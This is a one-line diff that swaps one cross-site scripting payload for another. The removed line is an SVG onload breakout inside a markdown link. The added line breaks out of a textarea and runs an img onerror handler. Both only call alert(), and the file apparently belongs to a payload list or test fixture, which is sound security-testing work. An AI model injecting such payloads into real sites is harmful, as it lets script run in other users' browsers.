@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=alert(document.domain)>)
+</textarea><img src=x onerror=alert(1)>
